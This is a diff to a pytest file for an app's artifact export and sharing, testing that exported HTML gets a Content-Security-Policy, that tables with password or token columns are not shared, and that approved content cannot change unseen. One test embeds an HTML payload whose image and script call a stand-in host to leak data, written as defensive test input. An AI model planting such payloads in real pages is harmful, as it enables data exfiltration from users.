@@ -47,11 +47,8 @@ def sheets_artifact():
 def test_each_type_exports_in_its_own_formats():
     page = artifacts.create("Ma page", "html", "<h1>x</h1>")
     data, name, media = artifacts.export(page["id"], "html")
-    assert (
-        data == b"<h1>x</h1>"
-        and name == "Ma-page.html"
-        and media.startswith("text/html")
-    )
+    assert data == artifacts.protected_html("<h1>x</h1>").encode()
+    assert name == "Ma-page.html" and media.startswith("text/html")
     note = artifacts.create("Notes", "markdown", "# t")
     assert artifacts.export(note["id"], "md")[1] == "Notes.md"
     for kind, fmt in (("html", "xlsx"), ("markdown", "html"), ("html", "csv")):
@@ -182,7 +179,8 @@ def test_sharing_is_a_sensitive_tool_with_the_exact_version_required():
 def test_what_would_be_sent_is_checked_before_anything_is_asked():
     made = artifacts.create("Page", "html", "<h1>ok</h1>")
     art, name, media, text = itg.artifact_share_content(made["id"], 1)
-    assert (name, media, text) == ("Page.html", "text/html", "<h1>ok</h1>")
+    assert (name, media) == ("Page.html", "text/html")
+    assert text == artifacts.protected_html("<h1>ok</h1>")
     for version in (None, 0, "1", True, 9):
         with pytest.raises(ValueError):
             itg.artifact_share_content(made["id"], version)
@@ -286,3 +284,98 @@ def test_title_lines_survive_an_export_and_a_new_import(home):
         ["1", "a"],
         ["2", "b"],
     ]
+
+
+# ---- what leaves the app keeps the policy of the app ---------------------------
+
+
+def test_the_policy_is_the_same_text_as_the_screen_uses():
+    import re
+    from pathlib import Path
+
+    ts = (
+        Path(__file__).parents[2] / "frontend/src/components/Workbench/artifactModel.ts"
+    )
+    source = ts.read_text(encoding="utf-8")
+    match = re.search(r"export const ARTIFACT_CSP =\s*\n?\s*\"([^\"]+)\"", source)
+    assert match, "ARTIFACT_CSP not found in artifactModel.ts"
+    assert match.group(1) == artifacts.ARTIFACT_CSP
+
+
+def test_an_exported_page_carries_the_policy_before_anything_of_its_own():
+    evil = '<img src="http://x.invalid/leak"><script>fetch("http://x.invalid")</script>'
+    made = artifacts.create("Piege", "html", evil)
+    data, _, _ = artifacts.export(made["id"], "html")
+    text = data.decode("utf-8")
+    assert text.startswith('<!doctype html><meta http-equiv="Content-Security-Policy"')
+    assert text.index("Content-Security-Policy") < text.index("<img")
+    assert "default-src 'none'" in text and text.endswith(evil)
+
+
+def test_a_page_goes_to_drive_with_the_same_policy(monkeypatch):
+    monkeypatch.setattr(isettings, "is_enabled", lambda key: True)
+    made = artifacts.create("Page", "html", "<h1>ok</h1>")
+    prompt = itg.artifact_share_prompt(made["id"], 1)
+    job = json.loads(prompt.partition("\n\n")[2])
+    assert job["content"] == artifacts.protected_html("<h1>ok</h1>")
+
+
+@pytest.mark.parametrize(
+    "csv_text",
+    [
+        "user,password\nalice,Hunter2Secret!",
+        "utilisateur,mot de passe\nbob,x1y2z3",
+        "k,API key\na,abc",
+    ],
+)
+def test_a_table_with_a_password_column_is_not_shared(csv_text):
+    made = artifacts.create("Comptes", "csv", csv_text)
+    with pytest.raises(ValueError, match="column"):
+        itg.artifact_share_content(made["id"], 1)
+
+
+def test_an_empty_secret_column_or_plain_columns_do_not_block():
+    ok = artifacts.create("Propre", "csv", "user,role\nalice,admin\n")
+    itg.artifact_share_content(ok["id"], 1)
+    empty = artifacts.create("Vide", "csv", "user,password\nalice,\n")
+    itg.artifact_share_content(empty["id"], 1)
+    sheets = artifacts.create(
+        "Feuilles",
+        "sheets",
+        json.dumps(
+            {
+                "sheets": [
+                    {"name": "s", "columns": ["a", "Token"], "rows": [["1", "zzz"]]}
+                ]
+            }
+        ),
+    )
+    with pytest.raises(ValueError, match="column"):
+        itg.artifact_share_content(sheets["id"], 1)
+
+
+def test_what_goes_must_be_what_the_card_showed(monkeypatch):
+    monkeypatch.setattr(isettings, "is_enabled", lambda key: True)
+    made = artifacts.create("Page", "markdown", "# vu sur la carte")
+    itg.describe("artifact_share", {"id": made["id"], "version": 1})
+    # Something rewrites the file of that version after the card was shown.
+    path = artifacts.root() / made["id"] / "v1.md"
+    path.write_text("# autre chose", encoding="utf-8")
+    with pytest.raises(ValueError, match="changed since"):
+        itg.artifact_share_prompt(made["id"], 1)
+    # Nothing was approved for this new text: a fresh card must be shown first.
+    itg.describe("artifact_share", {"id": made["id"], "version": 1})
+    assert "# autre chose" in itg.artifact_share_prompt(made["id"], 1)
+
+
+def test_the_share_is_in_the_journal_with_its_title_and_never_its_content(monkeypatch):
+    from openjarvis.server import journal
+
+    monkeypatch.setattr(isettings, "is_enabled", lambda key: True)
+    made = artifacts.create("Mon titre", "markdown", "contenu confidentiel du tableau")
+    itg.artifact_share_prompt(made["id"], 1)
+    logs = journal.read_logs(limit=50)
+    assert any(
+        "Mon titre" in e["message"] and "version 1" in e["message"] for e in logs
+    )
+    assert not any("confidentiel" in e["message"] for e in logs)
